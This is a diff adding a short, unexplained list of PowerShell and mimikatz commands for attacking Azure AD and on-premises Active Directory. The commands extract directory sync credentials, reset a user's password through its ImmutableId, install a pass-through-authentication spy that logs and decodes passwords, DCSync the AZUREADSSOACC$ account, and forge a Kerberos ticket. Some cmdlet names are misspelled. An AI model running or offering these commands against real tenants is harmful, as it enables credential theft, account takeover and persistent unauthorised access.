@@ -1,0 +1,14 @@
+PS > Import-Module C:\Users\Administrator\Documents\AADInternals\AADInternals.psd1
+PS > Get-AADIntSyncCredentials
+PS > $passwd = ConvertToSecureString 'password' -AsPlainText -Force
+PS > $creds = New-Object System.Management.Automation.PSCredential ("<Username>@<TenantName>.onmicrosoft.com", $passwd)
+PS > GetAADIntAccessTokenForAADGraph -Credentials $creds –SaveToCache
+PS > Get-AADIntUser -UserPrincipalName onpremadmin@defcorpsecure.onmicrosoft.com | select ImmutableId
+PS > Set-AADIntUserPassword -SourceAnchor "<IMMUTABLE-ID>" -Password "Password" -Verbose
+PS AADInternals> Install-AADIntPTASpy
+PS AADInternals> Get-AADIntPTASpyLog -DecodePasswords
+mimikatz.exe "lsadump::dcsync /user:AZUREADSSOACC$" exit
+mimikatz.exe "kerberos::golden /user:elrond
+/sid:S-1-5-21-2121516926-2695913149-3163778339 /id:1234
+/domain:contoso.local /rc4:f9969e088b2c13d93833d0ce436c76dd
+/target:aadg.windows.net.nsatc.net /service:HTTP /ptt" exit
